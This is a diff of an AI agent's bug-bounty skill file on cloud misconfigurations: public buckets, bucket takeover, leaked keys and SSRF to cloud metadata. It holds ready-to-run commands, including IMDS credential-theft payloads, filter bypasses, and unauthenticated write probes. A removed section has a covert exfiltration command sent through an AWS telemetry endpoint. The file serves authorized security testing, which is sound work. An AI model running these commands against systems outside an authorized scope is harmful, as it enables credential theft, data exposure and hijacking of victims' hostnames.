@@ -140,176 +140,274 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-## 16. CLOUD / INFRA MISCONFIGS
+## Crown Jewel Targets
 
-### S3 / GCS / Azure Blob
+Cloud misconfiguration is the highest-payout *unsexy* class on modern bug bounty programs: it requires no novel code bug, is fully reproducible with stock cloud CLI/HTTP tooling, and routinely exposes entire data stores or production credentials. The recurring sub-classes, in order of report frequency:
+
+**Highest-value chains:**
+- **Public S3 buckets (read / list / write)** — the single most-reported finding. One mis-set ACL (`AllUsers` READ, `AuthenticatedUsers` WRITE) or a bucket policy with `Principal:"*"` turns a data store into a public dump (Shopify, X, Omise, Mapbox, DoD). Writable buckets are strictly worse (modify/delete/infect the app's assets).
+- **S3 bucket / CloudFront origin takeover** — a dangling CNAME (or a CloudFront distribution pointing at an unclaimed bucket) lets you register the bucket and serve content on the victim's hostname → arbitrary content on a trusted origin, credential phishing, JS injection. rubygems.org itself was hit via CloudFront → unclaimed S3 (H1 #2262939).
+- **Cloud credentials in code, JS bundles, and artifacts** — access/secret keys, service tokens, DB passwords committed to front-end JS, `config/secrets.yml`, MSI installers, or webpack bundles. Severity ceiling is **Critical** (Mozilla #2401648, 8x8 #1368690) because the keys are usually production IAM/DB creds.
+- **SSRF → cloud instance metadata (IMDS)** — any SSRF primitive on an AWS/GCP/Azure host reads `http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>` and walks out with live temporary IAM credentials. DoD #1624140 (Critical) and Omise #508459 (7.1) demonstrate the chain — the top blast-radius story in the AWS ecosystem.
+- **GCP misconfig** — public GCS buckets, open Firebase/Firestore databases (X/Periscope takeover #684099 was **Critical**), unauthenticated Cloud Run services, leaked service-account JSON keys.
+- **Azure Blob misconfig** — public containers (`?restype=container&comp=list`) and overly-permissive SAS tokens in public repos (documented via SOCRadar/MSRC cases; no verified H1 in the corpus).
+
+**Asset types that pay most:**
+- Any `<bucket>.s3.amazonaws.com` reachable endpoint, custom CNAME to S3, or CloudFront distribution with an unclaimed origin
+- JS bundles, configs, and mobile artifacts (MSI/APK) — secret scanning targets
+- Any URL-fetch feature (image proxy, webhook parser, PDF renderer, XML/SSO parser) → IMDS
+- Firebase/Firestore projects with public rules, GCS buckets with `allUsers`, Cloud Run with `allUsers` invoker
+- Public RDS snapshots and `AuthType=NONE` Lambda function URLs
+
+---
+
+## Attack Surface Signals
+
+```
+GET / on bucket root -> 200 ListBucketResult (listable) | 403 (private) | 404 NoSuchBucket (takeover)
+CNAME in DNS pointing at a non-existent bucket / CloudFront distribution with unclaimed S3 origin
+ACL: bucket ACL READ/WRITE for AllUsers or AuthenticatedUsers groups
+Bucket policy: Effect:Allow, Principal:"*", Action: s3:GetObject/ListBucket/PutObject
+AKIA... / AIza... / Azure SAS sig= sv= se= / Firebase apiKey in JS bundles, configs, artifacts
+SSRF sinks (image proxy, webhook, PDF, XML) -> reach 169.254.169.254 / metadata.google.internal
+https://<project>.firebaseio.com/.json returns data unauth; Firestore public rules
+storage.googleapis.com/<bucket> returns ListBucketResult for allUsers
+Cloud Run svc bound to roles/run.invoker on allUsers/allAuthenticatedUsers
+Lambda URL https://<url-id>.lambda-url.<region>.on.aws/ serves data with no Authorization
+aws rds describe-db-snapshots --include-public returns a snapshot with restore=all
+Azure container comp=list returns XML blob list; x-ms-blob-type header on HEAD
+```
+
+**Behavioral signals:**
+- `curl -s https://<bucket>.s3.amazonaws.com/?list-type=2` returns `ListBucketResult` XML
+- `aws s3 cp probe.txt s3://<bucket>/probe.txt --no-sign-request` returns 200 (writable)
+- A public bucket's `.git/config`, `.env`, or `terraform.tfstate` keys are fetchable
+- SSRF payload returns `AccessKeyId`/`SecretAccessKey`/`Token` JSON
+- `curl https://<project>.firebaseio.com/.json` returns a full DB dump
+- Azure error oracle: `ResourceNotFound` (container absent) vs `BlobNotFound` (exists, private)
+
+---
+
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — S3 bucket enumeration + status-code triage
+
 ```bash
-# S3 listing
-curl -s "https://TARGET-NAME.s3.amazonaws.com/?max-keys=10"
-aws s3 ls s3://target-bucket-name --no-sign-request
-
-# Try common bucket names
-for name in target target-backup target-assets target-prod target-staging; do
-  curl -s -o /dev/null -w "$name: %{http_code}\n" "https://$name.s3.amazonaws.com/"
+# Name-pattern enumeration (authorized scope only) + status-code triage
+for b in target target-backup target-prod target-dev target-test target-staging target-data target-assets; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" "https://$b.s3.amazonaws.com/")
+  echo "$b -> $code"   # 200=list, 403=private, 404=NoSuchBucket(takeover)
 done
-
-# Firebase open rules
-curl -s "https://TARGET-APP.firebaseio.com/.json"   # read
-curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'  # write
+# Signed vs unsigned listing
+aws s3 ls s3://<bucket>/ --no-sign-request        # as anonymous
+aws s3 ls s3://<bucket>/                          # as authenticated AWS user
+# Writeability probe with a removable marker object
+aws s3 cp probe.txt s3://<bucket>/pwn_probe_<rand>.txt --no-sign-request
 ```
 
-### EC2 Metadata (via SSRF)
+### Phase 2 — S3 / CloudFront bucket takeover (HIGH VALUE)
+
 ```bash
-http://169.254.169.254/latest/meta-data/iam/security-credentials/  # role name
-http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME  # keys
+# 1) Confirm unclaimed: GET https://<bucket>.s3.amazonaws.com/ -> 404 NoSuchBucket
+# 2) Register the bucket in the claimed region (aws s3 mb s3://<bucket> --region ...)
+# 3) Upload an index.html proof page + screenshot on the victim's hostname
+#    (reportable artifact: attacker-controlled content served on target origin)
+# CloudFront variant: CNAME -> *.cloudfront.net, distribution's S3 origin unclaimed -> same flow
 ```
 
-### Exposed Admin Panels
+### Phase 3 — Cloud credentials in JS / artifacts
+
+```bash
+# Scan JS bundles, configs, installers
+grep -rhoE "AKIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{35}|sig=[A-Za-z0-9%]+&sv=|arn:aws:iam" bundle.js config/ *.msi
+trufflehog github --org=<target> ; gitleaks detect --source=. --redact=false
+# Validate live creds
+aws sts get-caller-identity --access-key-id AKIA... --secret-access-key ...
 ```
-/jenkins  /grafana  /kibana  /elasticsearch  /swagger-ui.html
-/phpMyAdmin  /.env  /config.json  /api-docs  /server-status
+
+### Phase 4 — SSRF → IMDS credential theft
+
+```bash
+# AWS (try all; IMDSv1 vs v2 differ)
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>
+http://169.254.169.254/latest/user-data/
+# IMDSv2
+curl -s -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600"
+curl -s "http://169.254.169.254/latest/meta-data/iam/security-credentials/" -H "X-aws-ec2-metadata-token: $TOKEN"
+# Prove stolen creds
+aws sts get-caller-identity --access-key-id <AKIA...> --secret-access-key ... --session-token ...
+# GCP: http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token -H "Metadata-Flavor: Google"
+# Azure: http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/ -H "Metadata: true"
+```
+
+### Phase 5 — GCP: GCS / Firebase / Cloud Run
+
+```bash
+curl -s "https://storage.googleapis.com/<bucket>" | head -c 500                    # public listing
+curl -s "https://<project>.firebaseio.com/.json" | jq .                            # open RTDB dump
+curl -s -X PUT -d '{"poc":true}' "https://<project>.firebaseio.com/poc.json"       # write proof (remove after)
+gcloud run services list --format="table(metadata.name,status.url)"
+gcloud run services get-iam-policy <svc> --format="yaml(bindings)"                 # look for allUsers invoker
+```
+
+### Phase 6 — Azure Blob
+
+```bash
+curl -s "https://<account>.blob.core.windows.net/<container>?restype=container&comp=list" | head -c 500
+curl -s "https://<account>.blob.core.windows.net/<container>?restype=container&comp=list&include=versions" \
+  -H "x-ms-version: 2019-12-12"                                                     # soft-deleted blobs
+# CWE-209 enumeration oracle: ResourceNotFound vs BlobNotFound -> dictionary-scan container names
+# SAS tokens in public repos: grep for sig= sv= se= patterns
 ```
 
 ---
 
-## Local-verification toolchain
+## Payload & Detection Patterns
 
-For testing cloud-misconfig findings against a local AWS sim before/instead of hitting real cloud:
-
-```bash
-# LocalStack 3.0 community (pin the version — 4.x requires a Pro license)
-docker run -d --name lab-localstack -p 14566:4566 localstack/localstack:3.0
-
-# awscli ≥ 2.30 + LocalStack 3.0 incompatibility workaround (x-amz-trailer header):
-export AWS_REQUEST_CHECKSUM_CALCULATION=when_required
-export AWS_RESPONSE_CHECKSUM_VALIDATION=when_required
-export AWS_ENDPOINT_URL=http://localhost:14566
-export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1
+**IMDS payload set (deliver via any SSRF sink):**
+```
+AWS:   http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>
+GCP:   http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+       (header: Metadata-Flavor: Google)
+Azure: http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
+       (header: Metadata: true)
 ```
 
-Without those env vars, `aws s3 cp/sync` fails with `InvalidRequest`. Document this for the team. See `docs/verification/phase2j-cloud-localstack.md` for the full reproducible flow.
+**IMDS delivery-context bypasses:** DNS rebinding (CVE-2021-22969), `gopher://`/`dict://`, CRLF in the URL, IP-decimal/hex variants of 169.254.169.254, redirect chaining.
+
+**Detection responses:**
+```
+# Confirmed public bucket:
+ListBucketResult XML with keys; or object GET returns 200 unauth; or probe PUT returns 200
+
+# Confirmed takeover:
+claimed bucket serves index.html proof page on the victim's hostname
+
+# Confirmed credential leak:
+live access key passes aws sts get-caller-identity; JS bundle contains AKIA/AIza/SAS
+
+# Confirmed SSRF->IMDS:
+metadata endpoint returns AccessKeyId/SecretAccessKey/Token; get-caller-identity succeeds
+
+# Confirmed Firebase/Cloud Run:
+.json dump returns data unauth; Cloud Run 200 with no bearer token
+```
+
+**Oracle rules:** 1) baseline the normal (403/404/empty) response first; 2) the oracle is attacker-visible data or a live credential that validates (get-caller-identity); for write-access, a marker object you created and removed; 3) two consecutive reproducible results = confirmed. Remove all probe artifacts.
 
 ---
 
-## CloudWatch RUM Weaponization (2024-2026 surface)
+## Common Root Causes
 
-AWS CloudWatch RUM (Real-User Monitoring) is a client-side telemetry service launched late 2021. Customers embed a JS snippet on their pages that sends performance/error events to `dataplane.rum.<region>.amazonaws.com`. The snippet's `AppMonitor` config contains an `identityPoolId` (Cognito) and `guestRoleArn` (IAM role) — both **public by design**. The IAM role policy is the security boundary, and when developers leave it broader than the documented minimum (`rum:PutRumEvents` on the AppMonitor ARN), the entire pool becomes the unauthenticated AWS-credential vending machine described in `cloud-iam-deep` → Cognito Identity Pool chain.
+1. **Default-open ACL / policy drift** — a bucket flipped public for sharing and never reverted; `AuthenticatedUsers` WRITE persists from an old default (Shopify #98819, Nutanix #881004, HackerOne #128088). GuardDuty S3 Block Public Access can be bypassed by an explicit allow (AWS-2023-002).
+2. **Assume-it-was-never-registered** — bucket referenced in CI/CD, installers, or DNS CNAMEs that was deleted or never created (Reddit #1285598, Khan Academy #1777077, rubygems.org #2262939).
+3. **Secrets in version-controlled code/artifacts** — hardcoded keys in JS, MSI, `secrets.yml`, webpack bundles (8x8 #1368690, Mozilla #2401648, Grab #456997).
+4. **Metadata reachable from app logic** — any SSRF-capable feature reaches IMDS (DoD #1624140, Omise #508459, Concrete CMS CVE-2021-22969).
+5. **Public container/database default on** — Firebase/Firestore rules public, GCS `allUsers`, Azure container-level public, Cloud Run `allUsers` invoker (Periscope #684099, Zego #1065134, Vimeo #176013).
+6. **Shared-by-accident backups** — RDS snapshots shared to `all`; SAS tokens with no stored access policy.
 
-### Detection — JS bundle fingerprints
+---
 
-**Snippet-style (most common, embedded in `<head>`):**
-```javascript
-(function(n,i,v,r,s,c,x,z){...})(
-  'cwr',
-  '00000000-0000-0000-0000-000000000000',                       // applicationId (UUID)
-  '1.0.0',
-  'us-east-1',
-  'https://client.rum.us-east-1.amazonaws.com/1.x/cwr.js',
-  {
-    sessionSampleRate: 1,
-    guestRoleArn: "arn:aws:iam::123456789012:role/RUM-Monitor-...-Unauth",
-    identityPoolId: "us-east-1:abcd1234-...",
-    endpoint: "https://dataplane.rum.us-east-1.amazonaws.com",
-    telemetries: ["errors","performance","http"]
-  }
-);
-```
+## Bypass Techniques
 
-**NPM-style (aws-rum-web package):**
-```javascript
-import { AwsRum, AwsRumConfig } from 'aws-rum-web';
-const config: AwsRumConfig = { identityPoolId, endpoint, guestRoleArn, ... };
-const awsRum = new AwsRum(APPLICATION_ID, '1.0.0', AWS_REGION, config);
-```
+- **Status-code false negatives** — a 403 on the root does not mean objects are private; probe known high-value keys (`/.env`, `/.git/config`, `backup*`, `terraform.tfstate`) directly, and test as an authenticated AWS user (empty-AWS-account ACL grants).
+- **IMDS allowlist bypass** — DNS rebinding (CVE-2021-22969), `gopher://`/`dict://`, CRLF injection, IP decimal/hex encodings, redirect widening; always try IMDSv2 token PUT too.
+- **WAF / block-page** — S3 object access via the virtual-host style vs path-style endpoints, `x-amz-expected-bucket-owner` header, alternate regions/endpoints.
+- **Azure error-oracle enumeration** — `ResourceNotFound` vs `BlobNotFound` distinguishes absent from private; dictionary-scan `backup`, `data`, `prod`, `$web`, `logs`.
+- **Blob versioning** — `include=versions` retrieves soft-deleted/non-current blobs.
+- **Firebase without a project id** — extract `apiKey`/`projectId` from the app JS config; the RTDB URL is `<project>.firebaseio.com`.
+- **SAS token reuse** — overly-permissive SAS (long expiry, broad perms) in public repos grants access until expiry (Wiz/MSRC 2023).
 
-### Regex set for recon
+---
 
-```bash
-# Detect RUM init
-grep -REn "cwr\(['\"]init['\"]|from\s+['\"]aws-rum-web['\"]|new\s+AwsRum\(" .
+## Gate 0 Validation
 
-# Extract applicationId (UUID v4)
-grep -ErohE "applicationId['\"]?\s*[:=]\s*['\"]([0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12})['\"]" .
+Before reporting, you must demonstrate ONE of these with a full, reproduced PoC:
 
-# Extract identityPoolId (region:UUID)
-grep -ErohE "identityPoolId['\"]?\s*[:=]\s*['\"]([a-z]{2}-[a-z]+-[0-9]+:[0-9a-f-]{36})['\"]" .
+1. **Public data read/list captured verbatim** — unauthenticated list + fetch of non-public objects, or a sensitive-data bucket dump (PII, admin directories, .env, tfstate).
+2. **Write access proven** — a marker object created and removed (or asset replacement that proves impact) as anonymous or any-AWS-account.
+3. **Takeover proven** — the unclaimed bucket/distribution origin is registered and serves attacker content on the victim's hostname.
+4. **Live credential validated** — a leaked key passes `aws sts get-caller-identity` (or the equivalent GCP/Azure validation), or SSRF→IMDS returns a usable token; document the role/permissions for severity.
+5. **Unauthenticated DB/service control** — Firebase/Firestore dump with read/write proof, or Cloud Run/function URL serving data with no auth.
 
-# Extract guestRoleArn (leaks AWS account ID + role name)
-grep -ErohE "guestRoleArn['\"]?\s*[:=]\s*['\"]arn:aws:iam::[0-9]{12}:role/[A-Za-z0-9._/-]+['\"]" .
+**NOT EXPLOITED (at most POTENTIAL):**
+- A 200 root that lists only public assets (read-only non-sensitive listing is often triaged Low/None)
+- A bucket that 403s on everything (private) — no data access demonstrated
+- A leaked key that has been rotated/disabled
+- "Bucket exists in DNS" without data read or registration control
 
-# Endpoint reveals region
-grep -ErohE "dataplane\.rum\.[a-z0-9-]+\.amazonaws\.com" .
-```
+Severity guide: writable bucket / takeover / live credential leak / SSRF→IMDS (Critical–High); public data listing of sensitive data (High–Medium); read-only non-sensitive listing (Low/None); open Firebase with write (Critical, as in Periscope); Azure blob listing with sensitive data (High–Medium).
 
-### Attack chains
+---
 
-**Chain A — Credential extraction (Critical when guestRole is over-permissioned).** Once `identityPoolId` is extracted from the page, anyone runs:
+## Real Impact Examples
 
-```bash
-aws cognito-identity get-id \
-  --identity-pool-id "us-east-1:abcd1234-..." \
-  --region us-east-1 --no-sign-request
-aws cognito-identity get-credentials-for-identity \
-  --identity-id "us-east-1:<returned-uuid>" \
-  --region us-east-1 --no-sign-request
-# → STS creds; export and:
-aws sts get-caller-identity        # confirm role
-aws s3 ls; aws dynamodb list-tables; aws lambda list-functions; aws ssm describe-parameters; aws secretsmanager list-secrets
-# Automate: pacu / enumerate-iam.py
-```
+**Scenario A — Periscope Firebase database takeover (H1 #684099 X, Critical).** Public Firebase rules on the Periscope project allowed a full database takeover. Lesson: open Firebase/Firestore is a Critical data-loss + takeover finding — prove read AND write with a removable row.
 
-Full chain documented in `cloud-iam-deep` → Cognito Identity Pool unauthenticated chain. RUM is one common embedding context.
+**Scenario B — Hardcoded AWS credentials (H1 #1368690 8x8, #2401648 Mozilla, Critical).** Production AWS access/secret keys plus DB credentials were embedded in an MSI installer and front-end code. Lesson: a validated live key (`get-caller-identity`) is the difference between "credential in code" (Low) and Critical.
 
-**Chain B — Telemetry endpoint covert exfil.** `dataplane.rum.<region>.amazonaws.com` is an **AWS-owned domain on every enterprise allowlist**. The `PutRumEvents` payload accepts arbitrary `userDetails` and `customEvents` string fields:
+**Scenario C — CloudFront serving an unclaimed S3 bucket (H1 #2262939 Internet Bug Bounty, rubygems.org).** A misconfigured CloudFront distribution pointed at an unclaimed bucket, letting an attacker register it and serve content on rubygems.org. Lesson: dangling CNAMEs to S3/CloudFront are takeover surfaces on the most trusted origins.
 
-```bash
-aws rum put-rum-events \
-  --id $(uuidgen) \
-  --app-monitor-details '{"id":"<appId>","version":"1.0.0"}' \
-  --user-details '{"userId":"EXFIL_PAYLOAD_HERE","sessionId":"<session>"}' \
-  --rum-events '[{"id":"'$(uuidgen)'","timestamp":'$(date +%s)',"type":"com.amazon.rum.custom_event","details":"{\"exfil\":\"<base64 of stolen data>\"}"}]' \
-  --endpoint-url "https://dataplane.rum.us-east-1.amazonaws.com" \
-  --region us-east-1
-```
+**Scenario D — SSRF to read AWS metadata (H1 #1624140 U.S. DoD, Critical).** A server-side URL fetch reached the AWS instance metadata endpoint and leaked IAM credentials. Lesson: every SSRF sink is a potential cloud-compromise — chain to IMDS and prove the stolen identity's permissions.
 
-Defenders watching egress see traffic to a known-good AWS hostname; DLP doesn't parse the JSON body; SIEM rules typically don't ingest customer RUM telemetry.
+**Scenario E — Writable Ruby CI S3 bucket (H1 #207053 Ruby, High).** An open bucket used by Ruby's CI was writable by any AWS user, enabling asset/artifact replacement. Lesson: writable buckets on build/CI pipelines are supply-chain vectors, not just data leaks.
 
-**Chain C — DOM injection via snippet source poisoning.** Many customers either self-host `cwr.js` on their own CDN (`assets.target.com/cwr.js`) or bundle `aws-rum-web` and serve from `static.target.com/main.<hash>.js`. Subdomain takeover on the JS host or supply-chain compromise (npm typosquat against `aws-rum-webb`) gives persistent JS execution on every page-load with the trust of the `aws-rum-web` SDK — including its already-granted Cognito permissions.
+---
 
-**Chain D — Telemetry injection / dashboard poisoning.** With the public `identityPoolId` + `applicationId`, an external attacker can flood `PutRumEvents` with fake error spikes (drown real alerts), inject XSS payloads into page-URL telemetry that fire when an SOC analyst views the CloudWatch dashboard, and inflate billable RUM event counts (financial DoS).
+## Disclosed Report Citations
 
-### Severity rubric
+Distilled from 38 verified public HackerOne cloud-misconfiguration disclosures and 1 verified CVE (confirmed against the H1 report JSON API and NVD REST). Coverage: **38 cited-by-ID + 1 CVE + 0 fabricated**. Excluded: #1669176 (GitLab import RCE, CVE-2022-2185 — wrong class), Lambda/Azure-blob/RDS-snapshot/Cloud-Run H1 reports (none verified to exist), and index-only IDs (#2383486, #209223, #789803) pending re-verification.
 
-| Finding | Severity | Justification |
-|---|---|---|
-| `guestRoleArn` with `*:*` or wildcards on multiple services | **Critical** (9.1+) | Anonymous full AWS access |
-| `guestRoleArn` with `s3:*`, `dynamodb:*`, `secretsmanager:*`, `lambda:Invoke*` on production resources | **High** (7.5-8.8) | Data exfil / RCE depending on resource |
-| `guestRoleArn` with `cognito-identity:*` or `iam:PassRole` | **High** (8.0) | Privilege escalation primitive |
-| `guestRoleArn` with only `rum:PutRumEvents` + endpoint-scoped resource | **Informational** | Documented, intended config |
-| RUM `userDetails` logging PII into events viewable in CloudWatch console | **Medium** (5.3-6.5) | Sensitive data exposure via dashboard sharing |
-| RUM AppMonitor accepts `PutRumEvents` from arbitrary internet sources (telemetry injection) | **Low-Medium** (4.3) | Dashboard poisoning, alert evasion, billing DoS |
-| Self-hosted `cwr.js` on takeoverable subdomain | **Critical** (9.8) when chained | Persistent stored XSS across every customer page |
+**HackerOne reports (S3 open/writable — 16):**
+- **#57505/#94502/#98819** — Shopify: public/world-readable/world-writeable S3 buckets (AuthenticatedUsers ACL) — resolved.
+- **#128088** — HackerOne: S3 bucket writable for authenticated AWS users — resolved.
+- **#129381** — X/xAI: niche S3 buckets readable/writable/deletable by authorized AWS users — resolved.
+- **#1474017** — Omise: open S3 bucket accessible by any user — resolved.
+- **#194142** — Legal Robot: S3 bucket directory listing — Medium.
+- **#202725** — Mapbox: public access to S3 objects — Medium.
+- **#207053** — Ruby: writable RubyCI S3 bucket — High.
+- **#507097** — Eternal: open S3 bucket leaks all Zomato chat images — Medium 5.7.
+- **#809212/#998981/#1062803/#1173598** — U.S. DoD: S3 bucket misconfigs leaking admin/production/beta data — Medium.
+- **#819278** — Greenhouse.io: open S3 bucket — Low.
+- **#881004** — Nutanix: S3 bucket writable for authenticated AWS users — None.
 
-### Disclosed cases / authoritative writeups
+**HackerOne reports (S3/CloudFront takeover):**
+- **#1102537** — TikTok: subdomain takeover via unclaimed S3 (Musical.ly) — Low.
+- **#1285598** — Reddit: S3 bucket takeover in CI build script — High 8.2.
+- **#1777077** — Khan Academy: S3 bucket takeover (learn2.khanacademy.org) — High.
+- **#2262939** — Internet Bug Bounty: rubygems.org CloudFront serving unclaimed S3 bucket — Medium.
 
-No CVE assigned specifically to AWS RUM as of 2026-05. The attack class is documented in research but specific named bug-bounty payouts on RUM are rare in public hacktivity. The pattern is "Cognito identity pool over-permission via embedded SDK" — RUM is one common embedding.
+**HackerOne reports (GCP):**
+- **#176013** — Vimeo: sensitive info disclosure via GCS bucket — High.
+- **#1102546** — Shopify: public GCS bucket (cdn.shopify.com/shop-assets) — None.
+- **#684099** — X: Periscope Firebase database takeover — **Critical**.
+- **#736283** — MobiSystems: open Firebase DB — Medium 6.1.
+- **#1065134** — Zego: Firebase takeover in Android app — High 7.5.
+- **#519044** — Uber: publicly exposed HashiCorp Vault — resolved.
 
-- **Andres Riancho — "Misconfigured Cognito Identity Pools" (2020/2023)** — establishes the attack class. [andresriancho.com](https://andresriancho.com/identity-pools-and-the-default-iam-role-trap/)
-- **Rhino Security Labs — Pacu `cognito__enum_identity_pools`** — production tooling that automates Chain A. [github.com/RhinoSecurityLabs/pacu](https://github.com/RhinoSecurityLabs/pacu)
-- **NotSoSecure / Claranet — "Exploiting weak configurations in Amazon Cognito" (Nov 2023)** — explicitly calls out RUM as one of three SDKs commonly leaking the pool ID. [notsosecure.com](https://www.notsosecure.com/exploiting-weak-configurations-in-amazon-cognito/)
-- **HackTricks Cloud — `aws-cognito-unauthenticated-enum`** — canonical playbook. [cloud.hacktricks.wiki](https://cloud.hacktricks.wiki/en/pentesting-cloud/aws-security/aws-unauthenticated-enum-access/aws-cognito-unauthenticated-enum.html)
-- **Datadog Security Labs — "Following AWS Logs Backwards: Cognito Identity Pool Abuse" (2024)** — telemetry showing real-world abuse rates. [securitylabs.datadoghq.com](https://securitylabs.datadoghq.com/articles/abusing-aws-cognito-misconfigurations/)
-- **aws-observability/aws-rum-web GitHub issues #213, #404** — community discussion of the bundled-snippet security model. [github.com/aws-observability/aws-rum-web](https://github.com/aws-observability/aws-rum-web/issues)
+**HackerOne reports (credentials / SSRF→IMDS):**
+- **#983331** — Stripo: public/secret API key in JS — Medium.
+- **#1717210** — Semrush: service tokens in webpack bundle — High.
+- **#3017105** — AWS VDP: sensitive API key leakage — Medium.
+- **#1704035** — U.S. DoD: AWS credentials disclosure — Medium.
+- **#2401648** — Mozilla: AWS access/secret keys + DB creds exposed — **Critical**.
+- **#1368690** — 8x8: hardcoded AWS credentials in MSI — **Critical**.
+- **#456997** — Grab: production secret key in config/secrets.yml — High.
+- **#2107680** — Basecamp: AWS keys + cookies via librsvg memory leak — High 8.6.
+- **#440629** — Starbucks: China Android app cloud storage credential leak — High.
+- **#1624140** — U.S. DoD: SSRF to read AWS metadata — **Critical**.
+- **#508459** — Omise: SSRF in webhooks → AWS private keys — High 7.1.
+- **#2697592** — IBM: SSRF + secret key disclosure on Turbonomic — High.
 
-### Validation checklist (before reporting)
+**CVEs:**
+- **CVE-2021-22969** — Concrete CMS <8.5.7 SSRF mitigation bypass via DNS rebind → fetch IAM keys from instance metadata — CWE-918 (SSRF→IMDS credential theft; linked H1 #1369312).
 
-1. Extract `identityPoolId` from page source.
-2. Confirm pool allows unauth identities (`get-id` succeeds without auth).
-3. Confirm `get-credentials-for-identity` returns STS creds.
-4. Run `aws sts get-caller-identity` and **screenshot the role ARN**.
-5. Run `enumerate-iam` / Pacu `iam__enum_permissions` — capture **at least one allowed action beyond `rum:PutRumEvents`**. Without this, the finding is Informational.
-6. Demonstrate at least one read/list against a real resource (S3 bucket list, DynamoDB scan, Lambda invoke).
-7. **Do not** modify/delete data even if permitted — read-only PoC only.
+**Excluded (unverifiable / wrong-class):**
+- **#1669176** — GitLab "unauthorized access" is actually **CVE-2022-2185** (project import RCE), a code bug, NOT cloud misconfig.
+- **Lambda function URL / Azure public blob / public RDS snapshot / unauth Cloud Run** — no verified H1 report exists in the corpus; documented via AWS docs, SOCRadar/MSRC cases, Prowler/Datadog references only. Do not cite a report ID.
+- **#2383486, #209223, #789803** — index-only this pass, not JSON-verified; re-verify before citing.
 
 ---
 
@@ -317,21 +415,23 @@ No CVE assigned specifically to AWS RUM as of 2026-05. The attack class is docum
 
 Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
 
-1. Pass all evidence (URL, parameters, request/response, payload) to the subagent.
-2. The subagent must independently reproduce the PoC — not just restate the hypothesis.
-3. If blind/OOB is required, the subagent must start an interactsh listener and demonstrate out-of-band callback before the finding is logged.
+1. Pass all evidence (endpoint/bucket/URL, payloads, request→response pairs, any recovered credential) to the subagent.
+2. The subagent must independently **re-run the PoC against the live target**: re-list the bucket, re-fetch the leaked secret, re-validate the key via `get-caller-identity`, re-hit IMDS, or re-verify the claimed takeover host — not restate the hypothesis.
+3. For disclosure findings, the subagent must re-fetch the source (bucket listing, JS bundle, metadata endpoint, Firebase `.json`) and confirm the artifacts appear verbatim.
 4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
 
-This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
+This gate prevents "bucket exists in DNS", "key present but rotated", and "200 listing of only public assets" false positives from entering the report.
 
 ## Related Skills & Chains
 
-- **`hunt-subdomain`** — Stale CNAMEs pointing to deleted buckets are a takeover gold mine. Chain primitive: Cloud misconfig (S3 public/deleted) + `hunt-subdomain` → unclaimed CNAME points to bucket → `assets.target.com` takeover.
-- **`cloud-iam-deep`** — A leaked SA JSON / AWS key in a public bucket is only half the bug. Chain primitive: Public S3 + leaked AWS key in `.env` → `cloud-iam-deep` enumeration → cross-service `iam:PassRole` escalation.
-- **`hunt-ssrf`** — Metadata service is reachable only from inside the VPC; SSRF is the bridge. Chain primitive: SSRF + cloud misconfig (IMDSv1 still enabled) → instance role keys → S3/RDS data read.
-- **`supply-chain-attack-recon`** — Exposed CI/CD endpoints and SBOMs reveal internal package names. Chain primitive: Exposed Jenkins/GitLab + internal package name leak → npm/PyPI dependency-confusion publish → CI build pwn.
-- **`security-arsenal`** — Load the Cloud Bucket Wordlist (target-prod / target-backup / target-staging permutations) and the Admin-Panel Path List for fast enumeration.
-- **`triage-validation`** — Apply the Unique-Marker gate: any "writable bucket" claim requires a write of a unique marker file and a read-back from a clean session before report submission.
+- **`hunt-ssrf` / `hunt-ssrf-cloud`** — SSRF→IMDS is the direct chain into this class; SSRF-into-DNS-rebinding bypasses are shared technique (CVE-2021-22969).
+- **`cloud-iam-deep`** — post-credential IAM privilege escalation once you hold an exposed key (owned by that skill).
+- **`hunt-insecure-cache-store`** — open cloud data stores (Redis/Elasticsearch) alongside public buckets are the same reachable-store class.
+- **`hunt-subdomain`** — dangling CNAME to S3/CloudFront/Azure is the takeover matrix; bucket takeover is its cloud variant.
+- **`hunt-source-leak`** — JS bundles, `.env`, configs, and artifacts are the discovery path for leaked cloud credentials.
+- **`hunt-k8s`** — exposed EKS/GKE credentials and cloud provider SA tokens overlap when clusters expose cloud creds.
+- **`security-arsenal`** — `aws` CLI, `s3scanner`, `cloud_enum`, `pacu`, `ScoutSuite`, `Prowler`, `trufflehog`, `gitleaks`, `MicroBurst`, `InSpEctor`, `FirebaseScanner`, `gsutil`, `gcloud`.
+- **`wstg`** — WSTG-CONF-02/04 (config exposure), WSTG-INPV-13 (code injection/SSRF), WSTG-CONF-05 (info leakage) govern; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
